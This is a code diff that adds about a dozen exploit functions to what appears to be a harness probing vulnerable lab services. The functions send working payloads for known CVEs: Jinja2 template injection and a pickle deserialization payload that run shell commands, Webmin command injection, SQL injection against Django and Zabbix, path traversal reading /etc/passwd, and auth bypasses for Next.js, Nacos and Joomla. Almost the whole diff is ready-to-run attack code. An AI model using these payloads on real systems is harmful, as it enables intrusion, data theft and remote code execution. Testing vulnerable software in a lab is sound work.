@@ -7,6 +7,7 @@ import base64
 import json
 import math
 import os
+import pickle
 import random
 import re
 import shlex
@@ -1061,6 +1062,322 @@ def _attack_apache_cxf_cve_2024_28752(host: str, port: int) -> tuple[int, dict[s
         "exploit": True,
         "effect": "ssrf_etc_hosts_read",
         "effect_verified": "127.0.0.1" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_django_cve_2022_34265(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = "/?date=xxxx'xxxx"
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "trunc_extract_sql_error_disclosure",
+        "effect_verified": "Error at /" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_flask_ssti(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    probe_path = "/?name={{233*233}}"
+    # README RCE payload, URL-encoded verbatim.
+    rce_query = (
+        "%7B%25%20for%20c%20in%20%5B%5D.__class__.__base__.__subclasses__()%20%25%7D%0A"
+        "%7B%25%20if%20c.__name__%20%3D%3D%20%27catch_warnings%27%20%25%7D%0A%20%20"
+        "%7B%25%20for%20b%20in%20c.__init__.__globals__.values()%20%25%7D%0A%20%20"
+        "%7B%25%20if%20b.__class__%20%3D%3D%20%7B%7D.__class__%20%25%7D%0A%20%20%20%20"
+        "%7B%25%20if%20%27eval%27%20in%20b.keys()%20%25%7D%0A%20%20%20%20%20%20"
+        "%7B%7B%20b%5B%27eval%27%5D(%27__import__(%22os%22).popen(%22id%22).read()%27)"
+        "%20%7D%7D%0A%20%20%20%20%7B%25%20endif%20%25%7D%0A%20%20"
+        "%7B%25%20endif%20%25%7D%0A%20%20%7B%25%20endfor%20%25%7D%0A"
+        "%7B%25%20endif%20%25%7D%0A%7B%25%20endfor%20%25%7D"
+    )
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{probe_path}", headers
+    )
+    rce_status, _rce_headers, rce_response = _http_exchange(
+        "GET", f"http://{host}:{port}/?name={rce_query}", headers
+    )
+    return 2, {
+        "headers": headers,
+        "method": "GET",
+        "path": probe_path,
+        "http_status": status,
+        "http_status_rce": rce_status,
+        "exploit": True,
+        "effect": "jinja2_ssti_expression_evaluation",
+        "effect_verified": "54289" in response,
+        "rce_effect": "jinja2_ssti_command_execution_id",
+        "rce_effect_verified": "uid=" in rce_response,
+        "response_excerpt": rce_response[:1024],
+    }
+
+
+def _attack_webmin_cve_2019_15107(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {
+        "X-Forwarded-For": ATTACKER_IP,
+        "Accept-Encoding": "gzip, deflate",
+        "Accept": "*/*",
+        "Accept-Language": "en",
+        "User-Agent": (
+            "Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)"
+        ),
+        "Connection": "close",
+        "Cookie": "redirect=1; testing=1; sid=x; sessiontest=1",
+        "Referer": f"https://{host}:{port}/session_login.cgi",
+        "Content-Type": "application/x-www-form-urlencoded",
+    }
+    path = "/password_change.cgi"
+    body = "user=rootxx&pam=&expired=2&old=test|id&new1=test2&new2=test2"
+    status: int | None = None
+    response = ""
+    scheme = ""
+    last_error: Exception | None = None
+    for candidate in ("https", "http"):
+        try:
+            status, _response_headers, response = _http_exchange(
+                "POST", f"{candidate}://{host}:{port}{path}", headers, body
+            )
+            scheme = candidate
+            break
+        except httpx.HTTPError as exc:
+            last_error = exc
+    if status is None:
+        raise RuntimeError(f"webmin probe failed on both https and http: {last_error}")
+    return 1, {
+        "headers": headers,
+        "method": "POST",
+        "path": path,
+        "scheme": scheme,
+        "body": body,
+        "http_status": status,
+        "exploit": True,
+        "effect": "preauth_password_reset_command_injection_id",
+        "effect_verified": "uid=" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_nacos_cve_2021_29441(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP, "User-Agent": "Nacos-Server"}
+    path = "/nacos/v1/auth/users?pageNo=1&pageSize=9"
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "user_agent_auth_bypass_user_list_disclosure",
+        "effect_verified": "pageItems" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_rails_cve_2018_3760(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = (
+        "/assets/file:%2f%2f/usr/src/blog/app/assets/images/"
+        "%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/etc/passwd"
+    )
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "sprockets_path_traversal_passwd_read",
+        "effect_verified": "root:" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_uwsgi_cve_2018_7490(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = "/..%2f..%2f..%2f..%2f..%2fetc/passwd"
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "uwsgi_php_path_traversal_passwd_read",
+        "effect_verified": "root:" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_metabase_cve_2021_41277(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = "/api/geojson?url=file:////etc/passwd"
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "geojson_url_local_file_disclosure_passwd",
+        "effect_verified": "root:" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_vite_cve_2025_30208(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = "/@fs/etc/passwd?raw??"
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "fs_deny_bypass_passwd_read",
+        "effect_verified": "root:" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_nextjs_cve_2025_29927(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    count = 0
+    baseline_status, baseline_headers, baseline_body = _http_exchange(
+        "GET", f"http://{host}:{port}/", headers
+    )
+    count += 1
+    redirected_to_login = (
+        baseline_status in (301, 302, 303, 307)
+        and "login" in str(baseline_headers.get("location", "")).lower()
+    )
+    login_status, _login_headers, login_body = _http_exchange(
+        "GET", f"http://{host}:{port}/login", headers
+    )
+    count += 1
+    bypass_status: int | None = None
+    response = ""
+    payload_used = ""
+    for payload in (
+        "middleware:middleware:middleware:middleware:middleware",
+        "src/middleware:src/middleware:src/middleware:src/middleware:src/middleware",
+    ):
+        bypass_headers = {"X-Forwarded-For": ATTACKER_IP, "x-middleware-subrequest": payload}
+        bypass_status, _bypass_headers, response = _http_exchange(
+            "GET", f"http://{host}:{port}/", bypass_headers
+        )
+        count += 1
+        payload_used = payload
+        if bypass_status == 200 and response and response != login_body:
+            break
+    return count, {
+        "headers": {"X-Forwarded-For": ATTACKER_IP},
+        "method": "GET",
+        "path": "/",
+        "http_status": bypass_status,
+        "baseline_status": baseline_status,
+        "baseline_redirect_to_login": redirected_to_login,
+        "baseline_body": baseline_body[:256],
+        "login_status": login_status,
+        "exploit": True,
+        "effect": "middleware_subrequest_auth_bypass_dashboard_access",
+        "effect_verified": (
+            bool(redirected_to_login)
+            and bypass_status == 200
+            and bool(response)
+            and response != login_body
+        ),
+        "middleware_subrequest_payload": payload_used,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_zabbix_cve_2016_10134(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = (
+        "/jsrpc.php?type=0&mode=1&method=screen.get&profileIdx=web.item.graph"
+        "&resourcetype=17&profileIdx2=updatexml(0,concat(0xa,user()),0)"
+    )
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "jsrpc_profileidx2_updatexml_sqli_error",
+        "effect_verified": "XPATH syntax error" in response or "Error in query" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_joomla_cve_2023_23752(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = "/api/index.php/v1/config/application?public=true"
+    baseline_status, _baseline_headers, _baseline_body = _http_exchange(
+        "GET", f"http://{host}:{port}/api/index.php/v1/config/application", headers
+    )
+    status, _response_headers, response = _http_exchange(
+        "GET", f"http://{host}:{port}{path}", headers
+    )
+    return 2, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "baseline_status": baseline_status,
+        "exploit": True,
+        "effect": "public_param_auth_bypass_config_disclosure",
+        "effect_verified": '"password"' in response
+        and '"host"' in response
+        and baseline_status != 200,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_python_unpickle(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+
+    class Exploit:
+        # README __reduce__ primitive, command output captured for response-verification.
+        def __reduce__(self) -> tuple[Any, tuple[str]]:
+            return (
+                eval,
+                ("{'username': __import__('os').popen('id').read().strip()}",),
+            )
+
+    payload = base64.b64encode(pickle.dumps(Exploit())).decode("ascii")
+    headers["Cookie"] = f"user={payload}"
+    status, _response_headers, response = _http_exchange("GET", f"http://{host}:{port}/", headers)
+    return 1, {
+        "headers": {"X-Forwarded-For": ATTACKER_IP},
+        "method": "GET",
+        "path": "/",
+        "body": f"user={payload}",
+        "http_status": status,
+        "exploit": True,
+        "effect": "pickle_deserialization_command_execution_id",
+        "effect_verified": "uid=" in response,
         "response_excerpt": response[:1024],
     }
 
@@ -2463,6 +2780,18 @@ _ATTACK_PROBES_BY_PATH.update(
         "phpunit/cve-2017-9841": _attack_phpunit_cve_2017_9841,
         "aj-report/cnvd-2024-15077": _attack_aj_report_cnvd_2024_15077,
         "apache-cxf/cve-2024-28752": _attack_apache_cxf_cve_2024_28752,
+        "django/cve-2022-34265": _attack_django_cve_2022_34265,
+        "flask/ssti": _attack_flask_ssti,
+        "webmin/cve-2019-15107": _attack_webmin_cve_2019_15107,
+        "nacos/cve-2021-29441": _attack_nacos_cve_2021_29441,
+        "rails/cve-2018-3760": _attack_rails_cve_2018_3760,
+        "uwsgi/cve-2018-7490": _attack_uwsgi_cve_2018_7490,
+        "metabase/cve-2021-41277": _attack_metabase_cve_2021_41277,
+        "vite/cve-2025-30208": _attack_vite_cve_2025_30208,
+        "next.js/cve-2025-29927": _attack_nextjs_cve_2025_29927,
+        "zabbix/cve-2016-10134": _attack_zabbix_cve_2016_10134,
+        "joomla/cve-2023-23752": _attack_joomla_cve_2023_23752,
+        "python/unpickle": _attack_python_unpickle,
     }
 )
 
